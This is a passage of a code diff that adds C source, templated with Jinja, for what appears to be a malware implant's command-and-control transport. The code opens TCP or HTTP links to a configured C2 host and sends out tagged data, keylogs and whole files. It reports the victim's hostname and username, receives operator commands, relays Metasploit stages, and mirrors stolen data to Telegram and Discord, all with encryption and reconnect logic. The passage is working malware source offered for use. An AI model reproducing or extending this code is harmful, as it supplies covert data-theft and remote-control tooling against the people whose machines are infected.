+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+{% endif %}
+
+static int g_rd_sock = -1;
+
+static int rd_sock_send_all(int fd, const void *buf, int len) {
+    int sent = 0;
+    while (sent < len) {
+        int n = (int)write(fd, (const char *)buf + sent, len - sent);
+        if (n <= 0) return -1;
+        sent += n;
+    }
+    return 0;
+}
+
+static int rd_sock_connect(void) {
+    if (g_rd_sock >= 0) return g_rd_sock;
+
+    struct addrinfo hints, *res;
+    memset(&hints, 0, sizeof(hints));
+    hints.ai_family = AF_UNSPEC;
+    hints.ai_socktype = SOCK_STREAM;
+    char port_str[8];
+    snprintf(port_str, sizeof(port_str), "%d", g_hp.http_port);
+
+    if (getaddrinfo((const char *)g_hp.c2_host, port_str, &hints, &res) != 0) return -1;
+
+    int fd = socket(res->ai_family, SOCK_STREAM, 0);
+    if (fd < 0) { freeaddrinfo(res); return -1; }
+
+    struct timeval tv = { 5, 0 };
+    setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+    setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+
+    if (connect(fd, res->ai_addr, res->ai_addrlen) != 0) {
+        close(fd); freeaddrinfo(res); return -1;
+    }
+    freeaddrinfo(res);
+    g_rd_sock = fd;
+    return fd;
+}
+
+static void rd_sock_close(void) {
+    if (g_rd_sock >= 0) { close(g_rd_sock); g_rd_sock = -1; }
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    ht_init_sid();
+    if (!g_ht_ident) ht_send_ident();
+{% if config.server_sign_pubkey_der is defined %}
+    if (!g_srv_authed) srv_auth_linux();
+{% endif %}
+{% if config.saas_pubkey_der is defined %}
+    if (!_sl_done) seal_exchange_linux();
+{% endif %}
+
+    int body_len = (data && data_sz > 0) ? data_sz : 0;
+
+    if (HT_SSL) {
+{% if config.saas_pubkey_der is defined %}
+        const void *send_ptr = body_len > 0 ? (const void *)data : (const void *)"";
+        int send_len = body_len;
+        unsigned char *enc_buf = NULL;
+        if (_sl_done && body_len > 0) {
+            int elen = 0;
+            enc_buf = seal_enc_linux(data, data_sz, &elen);
+            if (enc_buf) { send_ptr = enc_buf; send_len = elen; }
+        }
+        char hdrs[320];
+        if (enc_buf)
+            snprintf(hdrs, sizeof(hdrs),
+                "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Grevikt-Build: %s\r\nX-Seal: 1\r\n",
+                g_ht_sid, HT_AUTH_TOKEN);
+        else
+            snprintf(hdrs, sizeof(hdrs),
+                "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Grevikt-Build: %s\r\n",
+                g_ht_sid, HT_AUTH_TOKEN);
+        char *r = _tr_request("/api/rd/frame", hdrs, send_ptr, send_len, NULL);
+        if (enc_buf) free(enc_buf);
+{% else %}
+        char hdrs[256];
+        snprintf(hdrs, sizeof(hdrs),
+            "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Grevikt-Build: %s\r\n",
+            g_ht_sid, HT_AUTH_TOKEN);
+        char *r = _tr_request("/api/rd/frame", hdrs,
+            body_len > 0 ? data : (const unsigned char *)"", body_len, NULL);
+{% endif %}
+        if (!r) return 0;
+        int rlen = (int)strlen(r);
+        if (rlen > 0 && rlen < input_buf_sz) {
+            memcpy(input_buf, r, rlen);
+            input_buf[rlen] = '\0';
+        } else { rlen = 0; }
+        free(r);
+        return rlen;
+    }
+
+    int fd = rd_sock_connect();
+    if (fd < 0) return 0;
+
+    char hdr[512];
+    int hlen = snprintf(hdr, sizeof(hdr),
+        "POST /api/rd/frame HTTP/1.1\r\n"
+        "Host: %s:%d\r\n"
+        "Connection: keep-alive\r\n"
+        "Content-Type: application/octet-stream\r\n"
+        "Content-Length: %d\r\n"
+        "X-ID: %s\r\n"
+        "X-Grevikt-Build: %s\r\n"
+        "\r\n",
+        (const char *)g_hp.c2_host, g_hp.http_port, body_len, g_ht_sid, HT_AUTH_TOKEN);
+
+    if (rd_sock_send_all(fd, hdr, hlen) != 0) { rd_sock_close(); return 0; }
+
+    if (body_len > 0) {
+        if (rd_sock_send_all(fd, data, data_sz) != 0) { rd_sock_close(); return 0; }
+    }
+
+    char resp[8192];
+    int rpos = 0;
+    int content_len = -1;
+    int body_start = -1;
+
+    while (rpos < (int)sizeof(resp) - 1) {
+        int n = (int)read(fd, resp + rpos, sizeof(resp) - 1 - rpos);
+        if (n <= 0) { rd_sock_close(); return 0; }
+        rpos += n;
+        resp[rpos] = '\0';
+
+        if (body_start < 0) {
+            char *end = strstr(resp, "\r\n\r\n");
+            if (!end) continue;
+            body_start = (int)(end + 4 - resp);
+
+            char *cl = strcasestr(resp, "content-length:");
+            if (cl && cl < end) content_len = atoi(cl + 15);
+            else content_len = 0;
+        }
+
+        if (body_start >= 0 && content_len >= 0) {
+            if (rpos - body_start >= content_len) break;
+        }
+    }
+
+    if (body_start < 0 || content_len <= 0) return 0;
+
+    int rlen = content_len;
+    if (rlen >= input_buf_sz) rlen = 0;
+    if (rlen > 0) {
+        memcpy(input_buf, resp + body_start, rlen);
+        input_buf[rlen] = '\0';
+    }
+    return rlen;
+}
+
+#endif
+
+#endif /* HTTP_TRANSPORT */
+
+#ifdef TCP_TRANSPORT
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <lmcons.h>
+static SOCKET           g_exfil_sock = INVALID_SOCKET;
+static CRITICAL_SECTION g_exfil_lock;
+static int              g_lock_init  = 0;
+#else
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+#include <pthread.h>
+static int              g_exfil_sock = -1;
+static pthread_mutex_t  g_exfil_lock = PTHREAD_MUTEX_INITIALIZER;
+#endif
+
+#define EXFIL_HOST "{{ config.c2_host }}"
+#define EXFIL_PORT {{ config.c2_exfil_port | default(4445) }}
+
+{% if config.transport_key is defined and config.transport_key %}
+#include "c2_aes.h"
+static unsigned char _tk[] = {{ config.transport_key }};
+static aes256_ctr_t _ctr_send;
+static aes256_ctr_t _ctr_recv;
+static int _ctr_ready = 0;
+{% endif %}
+
+{% if config.server_sign_pubkey_win is defined %}
+/* ── Server-pinned authentication (TCP) ── */
+#ifdef _WIN32
+static const unsigned char _sign_pk[] = { {{ config.server_sign_pubkey_win }} };
+#define SIGN_PK_LEN {{ config.server_sign_pubkey_win_len }}
+
+typedef long SIGN_NT;
+#define SIGN_OK(s) ((SIGN_NT)(s) >= 0)
+typedef SIGN_NT (WINAPI *fn_sv_open)(void**, const wchar_t*, const wchar_t*, DWORD);
+typedef SIGN_NT (WINAPI *fn_sv_ikp)(void*, void*, const wchar_t*, void**, unsigned char*, DWORD, DWORD);
+typedef SIGN_NT (WINAPI *fn_sv_vs)(void*, void*, unsigned char*, DWORD, unsigned char*, DWORD, DWORD);
+typedef SIGN_NT (WINAPI *fn_sv_ch)(void*, void**, unsigned char*, DWORD, unsigned char*, DWORD, DWORD);
+typedef SIGN_NT (WINAPI *fn_sv_hd)(void*, unsigned char*, DWORD, DWORD);
+typedef SIGN_NT (WINAPI *fn_sv_fh)(void*, unsigned char*, DWORD, DWORD);
+typedef SIGN_NT (WINAPI *fn_sv_dh)(void*);
+
+static struct {
+    fn_sv_open Open; fn_sv_ikp ImportKey; fn_sv_vs Verify;
+    fn_sv_ch CrHash; fn_sv_hd HData; fn_sv_fh FinHash; fn_sv_dh DelHash;
+    void *hRsa, *hRsaKey, *hSha256;
+    int loaded;
+} _sv;
+
+static int sign_load(void) {
+    if (_sv.loaded) return 1;
+    HMODULE h = LoadLibraryA("bcrypt.dll");
+    if (!h) return 0;
+    _sv.Open      = (fn_sv_open)GetProcAddress(h, "BCryptOpenAlgorithmProvider");
+    _sv.ImportKey  = (fn_sv_ikp)GetProcAddress(h, "BCryptImportKeyPair");
+    _sv.Verify     = (fn_sv_vs)GetProcAddress(h, "BCryptVerifySignature");
+    _sv.CrHash     = (fn_sv_ch)GetProcAddress(h, "BCryptCreateHash");
+    _sv.HData      = (fn_sv_hd)GetProcAddress(h, "BCryptHashData");
+    _sv.FinHash    = (fn_sv_fh)GetProcAddress(h, "BCryptFinishHash");
+    _sv.DelHash    = (fn_sv_dh)GetProcAddress(h, "BCryptDestroyHash");
+    if (!_sv.Open || !_sv.ImportKey || !_sv.Verify ||
+        !_sv.CrHash || !_sv.HData || !_sv.FinHash || !_sv.DelHash) return 0;
+    if (!SIGN_OK(_sv.Open(&_sv.hRsa, L"RSA", NULL, 0))) return 0;
+    if (!SIGN_OK(_sv.ImportKey(_sv.hRsa, NULL, L"RSAPUBLICBLOB",
+            &_sv.hRsaKey, (unsigned char *)_sign_pk, SIGN_PK_LEN, 0))) return 0;
+    if (!SIGN_OK(_sv.Open(&_sv.hSha256, L"SHA256", NULL, 0))) return 0;
+    _sv.loaded = 1;
+    return 1;
+}
+
+static int sign_verify(const unsigned char *data, int data_len,
+                       const unsigned char *sig, int sig_len) {
+    if (!_sv.loaded && !sign_load()) return 0;
+    unsigned char hash[32];
+    void *hh = NULL;
+    if (!SIGN_OK(_sv.CrHash(_sv.hSha256, &hh, NULL, 0, NULL, 0, 0))) return 0;
+    _sv.HData(hh, (unsigned char *)data, data_len, 0);
+    _sv.FinHash(hh, hash, 32, 0);
+    _sv.DelHash(hh);
+    struct { const wchar_t *alg; } pkcs1 = { L"SHA256" };
+    return SIGN_OK(_sv.Verify(_sv.hRsaKey, &pkcs1, hash, 32,
+                              (unsigned char *)sig, sig_len, 2));
+}
+#else
+#ifndef SIGN_DER_DEFINED
+#define SIGN_DER_DEFINED
+static const unsigned char _sign_pk_der[] = { {{ config.server_sign_pubkey_der }} };
+#define SIGN_DER_LEN {{ config.server_sign_pubkey_der_len }}
+#endif
+
+static int sign_verify(const unsigned char *data, int data_len,
+                       const unsigned char *sig, int sig_len) {
+    char pk_f[] = "/tmp/.gv_svpk_XXXXXX";
+    int pkfd = mkstemp(pk_f);
+    if (pkfd < 0) return 0;
+    write(pkfd, _sign_pk_der, SIGN_DER_LEN);
+    close(pkfd);
+    char sig_f[] = "/tmp/.gv_svsig_XXXXXX";
+    int sfd = mkstemp(sig_f);
+    if (sfd < 0) { unlink(pk_f); return 0; }
+    write(sfd, sig, sig_len);
+    close(sfd);
+    char dat_f[] = "/tmp/.gv_svdat_XXXXXX";
+    int dfd = mkstemp(dat_f);
+    if (dfd < 0) { unlink(pk_f); unlink(sig_f); return 0; }
+    write(dfd, data, data_len);
+    close(dfd);
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd),
+        "openssl dgst -sha256 -verify '%s' -keyform DER -signature '%s' '%s' >/dev/null 2>&1",
+        pk_f, sig_f, dat_f);
+    int rc = system(cmd);
+    unlink(pk_f); unlink(sig_f); unlink(dat_f);
+    return rc == 0;
+}
+#endif
+{% endif %}
+
+static void exfil_lock(void) {
+#ifdef _WIN32
+    if (!g_lock_init) {
+        InitializeCriticalSection(&g_exfil_lock);
+        g_lock_init = 1;
+    }
+    EnterCriticalSection(&g_exfil_lock);
+#else
+    pthread_mutex_lock(&g_exfil_lock);
+#endif
+}
+
+static void exfil_unlock(void) {
+#ifdef _WIN32
+    LeaveCriticalSection(&g_exfil_lock);
+#else
+    pthread_mutex_unlock(&g_exfil_lock);
+#endif
+}
+
+/* Large enough for a whole MSF frame: the stage frame carries the full
+   stageless payload (about 270 KB), and relay frames are up to 8 KB.
+   A 512-byte buffer silently dropped every one of them. */
+#define C2_CMD_ACCUM_MAX (1024 * 1024)
+static char _cmd_accum[C2_CMD_ACCUM_MAX];
+static int  _cmd_accum_pos = 0;
+
+static void exfil_close_locked(void) {
+#ifdef _WIN32
+    if (g_exfil_sock != INVALID_SOCKET) {
+        closesocket(g_exfil_sock);
+        g_exfil_sock = INVALID_SOCKET;
+    }
+#else
+    if (g_exfil_sock >= 0) { close(g_exfil_sock); g_exfil_sock = -1; }
+#endif
+}
+
+static int exfil_send_locked(const char *buf, int len) {
+    char *tmp = (char *)malloc(len);
+    if (!tmp) return 0;
+    memcpy(tmp, buf, len);
+{% if config.transport_key is defined and config.transport_key %}
+    if (_ctr_ready)
+        aes256_ctr_crypt(&_ctr_send, (uint8_t *)tmp, len);
+{% endif %}
+
+    int sent = 0;
+    while (sent < len) {
+#ifdef _WIN32
+        int r = send(g_exfil_sock, tmp + sent, len - sent, 0);
+#else
+        int r = (int)send(g_exfil_sock, tmp + sent, len - sent, MSG_NOSIGNAL);
+#endif
+        if (r <= 0) {
+            /* A failed send means the link is dead. Close it here, or the
+               next poll keeps using the broken socket and never reconnects. */
+            exfil_close_locked();
+            _cmd_accum_pos = 0;
+            free(tmp);
+            return 0;
+        }
+        sent += r;
+    }
+    free(tmp);
+    return 1;
+}
+
+static void exfil_send_ident_locked(void);
+
+static int exfil_ensure_connected(void) {
+#ifdef _WIN32
+    if (g_exfil_sock != INVALID_SOCKET) return 1;
+#else
+    if (g_exfil_sock >= 0) return 1;
+#endif
+
+{% if p2p_parent_host %}
+    {
+        int _pfd = p2p_child_connect();
+        if (_pfd < 0) return 0;
+        g_exfil_sock = _pfd;
+    }
+{% else %}
+    char _port_str[8];
+    snprintf(_port_str, sizeof(_port_str), "%d", EXFIL_PORT);
+    struct addrinfo _hints, *_res;
+    memset(&_hints, 0, sizeof(_hints));
+    _hints.ai_family   = AF_UNSPEC;
+    _hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo(EXFIL_HOST, _port_str, &_hints, &_res) != 0) return 0;
+
+#ifdef _WIN32
+    SOCKET s = socket(_res->ai_family, SOCK_STREAM, IPPROTO_TCP);
+    if (s == INVALID_SOCKET) { freeaddrinfo(_res); return 0; }
+    if (connect(s, _res->ai_addr, (int)_res->ai_addrlen) != 0) {
+        freeaddrinfo(_res); closesocket(s); return 0;
+    }
+#else
+    int s = socket(_res->ai_family, SOCK_STREAM, 0);
+    if (s < 0) { freeaddrinfo(_res); return 0; }
+    if (connect(s, _res->ai_addr, _res->ai_addrlen) != 0) {
+        freeaddrinfo(_res); close(s); return 0;
+    }
+#endif
+    freeaddrinfo(_res);
+    g_exfil_sock = s;
+{% endif %}
+    _cmd_accum_pos = 0;
+
+{% if config.transport_key is defined and config.transport_key %}
+    {
+        unsigned char nonces[32];
+#ifdef _WIN32
+        typedef long (WINAPI *fn_rng)(void*, unsigned char*, unsigned long, unsigned long);
+        HMODULE hbc = LoadLibraryA("bcrypt.dll");
+        fn_rng pRng = hbc ? (fn_rng)GetProcAddress(hbc, "BCryptGenRandom") : NULL;
+        if (pRng) pRng(NULL, nonces, 32, 2);
+        else { for (int i = 0; i < 32; i++) nonces[i] = (unsigned char)(GetTickCount() ^ (i * 7)); }
+#else
+        FILE *rng = fopen("/dev/urandom", "rb");
+        if (rng) { fread(nonces, 1, 32, rng); fclose(rng); }
+        else { for (int i = 0; i < 32; i++) nonces[i] = (unsigned char)i; }
+#endif
+        aes256_ctr_init(&_ctr_send, _tk, nonces);
+        aes256_ctr_init(&_ctr_recv, _tk, nonces + 16);
+        _ctr_ready = 1;
+
+        unsigned char handshake[36];
+        memcpy(handshake, _tk, 4);
+        memcpy(handshake + 4, nonces, 32);
+#ifdef _WIN32
+        send(g_exfil_sock, (const char *)handshake, 36, 0);
+#else
+        send(g_exfil_sock, handshake, 36, MSG_NOSIGNAL);
+#endif
+    }
+{% if config.server_sign_pubkey_win is defined %}
+    {
+        unsigned char challenge[32];
+#ifdef _WIN32
+        if (!sign_load()) { exfil_close_locked(); return 0; }
+        typedef long (WINAPI *fn_rng2)(void*, unsigned char*, unsigned long, unsigned long);
+        HMODULE hbc2 = LoadLibraryA("bcrypt.dll");
+        fn_rng2 pRng2 = hbc2 ? (fn_rng2)GetProcAddress(hbc2, "BCryptGenRandom") : NULL;
+        if (pRng2) pRng2(NULL, challenge, 32, 2);
+        else { for (int i = 0; i < 32; i++) challenge[i] = (unsigned char)(GetTickCount() ^ (i * 13)); }
+#else
+        FILE *rng2 = fopen("/dev/urandom", "rb");
+        if (rng2) { fread(challenge, 1, 32, rng2); fclose(rng2); }
+        else { for (int i = 0; i < 32; i++) challenge[i] = (unsigned char)i; }
+#endif
+        if (!exfil_send_locked((const char *)challenge, 32)) {
+            exfil_close_locked(); return 0;
+        }
+
+        unsigned char sig[256];
+        int sig_pos = 0;
+        while (sig_pos < 256) {
+#ifdef _WIN32
+            int r = recv(g_exfil_sock, (char *)(sig + sig_pos), 256 - sig_pos, 0);
+#else
+            int r = (int)recv(g_exfil_sock, sig + sig_pos, 256 - sig_pos, 0);
+#endif
+            if (r <= 0) { exfil_close_locked(); return 0; }
+            sig_pos += r;
+        }
+        if (_ctr_ready)
+            aes256_ctr_crypt(&_ctr_recv, sig, 256);
+
+        if (!sign_verify(challenge, 32, sig, 256)) {
+            exfil_close_locked(); return 0;
+        }
+    }
+{% endif %}
+{% else %}
+    {
+        /* null fingerprint: signals plaintext mode to the server so it reads
+           the stream correctly without consuming the start of the IDENT frame */
+        static const char _null_fp[4] = {0, 0, 0, 0};
+#ifdef _WIN32
+        send(g_exfil_sock, _null_fp, 4, 0);
+#else
+        send(g_exfil_sock, _null_fp, 4, MSG_NOSIGNAL);
+#endif
+    }
+{% endif %}
+
+    exfil_send_ident_locked();
+{% if p2p_parent_session_id %}
+    {
+        const char _p2p_psid[] = "{{ p2p_parent_session_id }}";
+        int  _psid_len = (int)(sizeof(_p2p_psid) - 1);
+        char _phdr[64];
+        int  _phlen = snprintf(_phdr, sizeof(_phdr), "<<<PARENT:%d>>>\n", _psid_len);
+        const char _pfoot[] = "<<<END>>>\n";
+        exfil_send_locked(_phdr,    _phlen);
+        exfil_send_locked(_p2p_psid, _psid_len);
+        exfil_send_locked(_pfoot,   (int)(sizeof(_pfoot) - 1));
+    }
+{% endif %}
+    return 1;
+}
+
+static void exfil_send_ident_locked(void) {
+    char hostname[64] = "unknown", username[64] = "unknown";
+#ifdef _WIN32
+    DWORD sz;
+    sz = (DWORD)sizeof(hostname); GetComputerNameA(hostname, &sz);
+    GetEnvironmentVariableA("USERNAME", username, (DWORD)sizeof(username));
+#else
+    gethostname(hostname, sizeof(hostname) - 1);
+    const char *u = getenv("USER");
+    if (!u) u = getenv("LOGNAME");
+    if (u) strncpy(username, u, sizeof(username) - 1);
+#endif
+    const char *os_type =
+#ifdef _WIN32
+        "windows";
+#else
+        "linux";
+#endif
+    char body[200];
+    int  blen = snprintf(body, sizeof(body), "%s\n%s\n%s", hostname, username, os_type);
+    char hdr[64];
+    int  hlen = snprintf(hdr, sizeof(hdr), "<<<IDENT:%d>>>\n", blen);
+    const char foot[] = "<<<END>>>\n";
+    exfil_send_locked(hdr,  hlen);
+    exfil_send_locked(body, blen);
+    exfil_send_locked(foot, (int)(sizeof(foot) - 1));
+}
+
+{% if dual_transport %}static{% endif %} void {% if dual_transport %}_tcp_{% endif %}c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+
+    exfil_lock();
+
+    char header[128];
+    int hlen = snprintf(header, sizeof(header), "<<<%.64s:%d>>>\n", tag, data_len);
+    const char footer[] = "<<<END>>>\n";
+    int _tcp_ok = 0;
+
+    for (int attempt = 0; attempt < 2; attempt++) {
+        if (!exfil_ensure_connected()) break;
+        if (exfil_send_locked(header, hlen) &&
+            exfil_send_locked(data,   data_len) &&
+            exfil_send_locked(footer, (int)(sizeof(footer) - 1)))
+            { _tcp_ok = 1; break; }
+        exfil_close_locked();
+    }
+
+    exfil_unlock();
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+    if (_tcp_ok) _obuf_flush({% if dual_transport %}_tcp_{% endif %}c2_exfil);
+    else _obuf_append(tag, data, data_len);
+{% endif %}
+
+{% if not dual_transport %}
+{% if telegram_enabled %}
+    if (strcmp(tag, "KEYLOG") != 0)
+        tg_exfil_hook(tag, (const unsigned char *)data, data_len);
+{% endif %}
+{% if discord_enabled %}
+    if (strcmp(tag, "KEYLOG") != 0)
+        dc_exfil_hook(tag, (const unsigned char *)data, data_len);
+{% endif %}
+{% endif %}
+}
+
+{% if dual_transport %}static{% endif %} void {% if dual_transport %}_tcp_{% endif %}exfil_poll_cmd(void) {
+    if (c2_cmd_is_pending()) return;
+    exfil_lock();
+#ifdef _WIN32
+    if (g_exfil_sock == INVALID_SOCKET) {
+        exfil_ensure_connected();
+        exfil_unlock(); return;
+    }
+    /* Wait for data with select, then peek. FIONREAD is not enough: it also
+       returns 0 when the server has closed the socket, so a dead connection
+       was never noticed and the implant never reconnected. */
+    {
+        fd_set rs;
+        FD_ZERO(&rs);
+        FD_SET(g_exfil_sock, &rs);
+        struct timeval tv0;
+        tv0.tv_sec = 0;
+        tv0.tv_usec = 0;
+        int rd = select(0, &rs, NULL, NULL, &tv0);
+        if (rd < 0) {
+            exfil_close_locked();
+            _cmd_accum_pos = 0;
+            exfil_unlock(); return;
+        }
+        if (rd == 0) { exfil_unlock(); return; }
+        char peeked;
+        int pk = recv(g_exfil_sock, &peeked, 1, MSG_PEEK);
+        if (pk == 0) {
+            /* Peer closed: drop the socket so the next tick reconnects. */
+            exfil_close_locked();
+            _cmd_accum_pos = 0;
+            exfil_unlock(); return;
+        }
+        if (pk == SOCKET_ERROR) {
+            exfil_close_locked();
+            _cmd_accum_pos = 0;
+            exfil_unlock(); return;
+        }
+    }
+#else
+    if (g_exfil_sock < 0) {
+        exfil_ensure_connected();
+        exfil_unlock(); return;
+    }
+    char peek;
+    int r = (int)recv(g_exfil_sock, &peek, 1, MSG_PEEK | MSG_DONTWAIT);
+    if (r <= 0) { exfil_unlock(); return; }
+#endif
+    char buf[16384];
+    int n = 0;
+#ifdef _WIN32
+    n = recv(g_exfil_sock, buf, (int)sizeof(buf), 0);
+#else
+    n = (int)recv(g_exfil_sock, buf, sizeof(buf), MSG_DONTWAIT);
+#endif
+    if (n <= 0) {
+        exfil_close_locked();
+        _cmd_accum_pos = 0;
+        exfil_unlock();
+        return;
+    }
+    exfil_unlock();
+{% if config.transport_key is defined and config.transport_key %}
+    if (_ctr_ready)
+        aes256_ctr_crypt(&_ctr_recv, (uint8_t *)buf, n);
+{% endif %}
+
+    /* Only reset when a single frame can never fit. The old code reset on
+       every partial frame, so anything over 511 bytes was lost. */
+    if (_cmd_accum_pos + n > (int)sizeof(_cmd_accum) - 2)
+        _cmd_accum_pos = 0;
+    memcpy(_cmd_accum + _cmd_accum_pos, buf, n);
+    _cmd_accum_pos += n;
+    _cmd_accum[_cmd_accum_pos] = '\0';
+
+{% if msf_tunnel_enabled %}
+parse_msf_again:;
+    /* Frames can share one buffer, and "<<<CMD:msf_start:PORT>>>" comes before
+       the stage. The binary blocks below run first, so the stage used to load
+       while the arm command was still unread (armed=0) and was dropped.
+       If a CMD comes first in the buffer, run it now and stop parsing: the
+       rest of the buffer stays for the next poll, after the command is
+       dispatched. */
+    {
+        char *_ms = strstr(_cmd_accum, "<<<MSFSTAGE:");
+        char *_md = strstr(_cmd_accum, "<<<MSFDATA:");
+        char *_cm = strstr(_cmd_accum, "<<<CMD:");
+        if (_cm && (!_ms || _cm < _ms) && (!_md || _cm < _md)) {
+            char *_ce = strstr(_cm + 7, ">>>");
+            if (!_ce) return;               /* header not complete yet */
+            int _clen = (int)(_ce - (_cm + 7));
+            if (_clen > 0 && _clen < 512) {
+                char _cbuf[512];
+                memcpy(_cbuf, _cm + 7, _clen);
+                _cbuf[_clen] = '\0';
+                c2_cmd_set(_cbuf);
+            }
+            int _used = (int)((_ce + 3) - _cmd_accum);
+            if (_used < _cmd_accum_pos && _cmd_accum[_used] == '\n') _used++;
+            int _remain = _cmd_accum_pos - _used;
+            if (_remain > 0) memmove(_cmd_accum, _cmd_accum + _used, _remain);
+            _cmd_accum_pos = (_remain > 0) ? _remain : 0;
+            _cmd_accum[_cmd_accum_pos] = '\0';
+            return;
+        }
+    }
+    /* MSFSTAGE binary frame: <<<MSFSTAGE:N>>>\n<N bytes><<<END>>>\n */
+    {
+        char *ms = strstr(_cmd_accum, "<<<MSFSTAGE:");
+        if (ms) {
+            char *mse = strstr(ms + 12, ">>>\n");
+            if (mse) {
+                int stage_len = atoi(ms + 12);
+                char *data_start = mse + 4;
+                int data_avail = _cmd_accum_pos - (int)(data_start - _cmd_accum);
+                if (stage_len > 0 && data_avail >= stage_len + 10) {
+                    msf_tunnel_recv_stage((const unsigned char *)ms,
+                                         (int)((data_start - ms) + stage_len + 10));
+                    int consumed = (int)((data_start + stage_len + 10) - _cmd_accum);
+                    int remain = _cmd_accum_pos - consumed;
+                    if (remain > 0) memmove(_cmd_accum, _cmd_accum + consumed, remain);
+                    _cmd_accum_pos = (remain > 0) ? remain : 0;
+                    goto parse_msf_again;
+                }
+                /* Frame not complete yet: keep the bytes and wait. */
+                return;
+            }
+        }
+    }
+    /* MSFDATA relay frame: <<<MSFDATA:N>>>\n<N bytes><<<END>>>\n */
+    {
+        char *md = strstr(_cmd_accum, "<<<MSFDATA:");
+        if (md) {
+            char *mde = strstr(md + 11, ">>>\n");
+            if (mde) {
+                int mdata_len = atoi(md + 11);
+                char *mdata_start = mde + 4;
+                int mdata_avail = _cmd_accum_pos - (int)(mdata_start - _cmd_accum);
+                if (mdata_len > 0 && mdata_avail >= mdata_len + 10) {
+                    msf_tunnel_recv_data((const unsigned char *)md,
+                                        (int)((mdata_start - md) + mdata_len + 10));
+                    int consumed = (int)((mdata_start + mdata_len + 10) - _cmd_accum);
+                    int remain = _cmd_accum_pos - consumed;
+                    if (remain > 0) memmove(_cmd_accum, _cmd_accum + consumed, remain);
+                    _cmd_accum_pos = (remain > 0) ? remain : 0;
+                    goto parse_msf_again;
+                }
+                /* Frame not complete yet: keep the bytes and wait. */
+                return;
+            }
+        }
+    }
+{% endif %}
+    while (1) {
+        char *s = strstr(_cmd_accum, "<<<CMD:");
+        if (!s) {
+            /* Keep a half-received frame header (e.g. "<<<MSFST") instead of
+               throwing the buffer away. */
+            char *keep = strstr(_cmd_accum, "<<<");
+            if (keep) {
+                int remain = _cmd_accum_pos - (int)(keep - _cmd_accum);
+                memmove(_cmd_accum, keep, remain);
+                _cmd_accum_pos = remain;
+                _cmd_accum[_cmd_accum_pos] = '\0';
+            } else {
+                _cmd_accum_pos = 0;
+            }
+            return;
+        }
+        char *e = strstr(s + 7, ">>>");
+        if (!e) {
+            int remain = _cmd_accum_pos - (int)(s - _cmd_accum);
+            memmove(_cmd_accum, s, remain);
+            _cmd_accum_pos = remain;
+            return;
+        }
+        int cmd_len = (int)(e - (s + 7));
+        if (cmd_len > 0 && cmd_len < 512) {
+            char cmd[512];
+            memcpy(cmd, s + 7, cmd_len);
+            cmd[cmd_len] = '\0';
+            c2_cmd_set(cmd);
+        }
+        int consumed = (int)((e + 3) - _cmd_accum);
+        if (consumed < _cmd_accum_pos && _cmd_accum[consumed] == '\n') consumed++;
+        int remain = _cmd_accum_pos - consumed;
+        if (remain > 0) memmove(_cmd_accum, _cmd_accum + consumed, remain);
+        _cmd_accum_pos = remain;
+        if (remain <= 0) return;
+    }
+{% if msf_tunnel_enabled %}
+{% endif %}
+}
+
+{% if not dual_transport %}
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 50 * 1024 * 1024) { fclose(f); return; }
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
+    c2_exfil(tag, buf, (int)sz);
+    free(buf);
+}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+    (void)data; (void)data_len;
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+int c2_rd_frame(const unsigned char *data, int data_sz,
+                char *input_buf, int input_buf_sz) {
+    (void)data; (void)data_sz;
+    (void)input_buf; (void)input_buf_sz;
+    return 0;
+}
+{% endif %}
+
+#endif /* TCP_TRANSPORT */
+
+/* ══════════ Dual-transport unified dispatch ══════════ */
+{% if dual_transport %}
+
+static int _tcp_active = {{ 1 if config.transports[0] == "tcp" else 0 }};
+static int _tcp_recheck_ticks = 0;
+#define TCP_RECONNECT_INTERVAL 30
+
+static int _tcp_sock_alive(void) {
+#ifdef _WIN32
+    return (g_exfil_sock != INVALID_SOCKET);
+#else
+    return (g_exfil_sock >= 0);
+#endif
+}
+
+void c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+
+    if (_tcp_active) {
+        _tcp_c2_exfil(tag, data, data_len);
+        exfil_lock();
+        int ok = _tcp_sock_alive();
+        exfil_unlock();
+        if (ok) goto hooks;
+        _tcp_active = 0;
+        _tcp_recheck_ticks = 0;
+    }
+    _ht_c2_exfil(tag, data, data_len);
+
+hooks:
+{% if telegram_enabled %}
+    if (strcmp(tag, "KEYLOG") != 0)
+        tg_exfil_hook(tag, (const unsigned char *)data, data_len);
+{% endif %}
+{% if discord_enabled %}
+    if (strcmp(tag, "KEYLOG") != 0)
+        dc_exfil_hook(tag, (const unsigned char *)data, data_len);
+{% endif %}
+    (void)0;
+}
+
+void exfil_poll_cmd(void) {
+    if (c2_cmd_is_pending()) return;
+    if (!_tcp_active && ++_tcp_recheck_ticks % TCP_RECONNECT_INTERVAL == 0) {
+        exfil_lock();
+        if (exfil_ensure_connected()) {
+            exfil_unlock();
+            _tcp_active = 1;
+            return;
+        }
+        exfil_unlock();
+    }
+    if (_tcp_active) {
+        _tcp_exfil_poll_cmd();
+        exfil_lock();
+        int ok = _tcp_sock_alive();
+        exfil_unlock();
+        if (ok) return;
+        _tcp_active = 0;
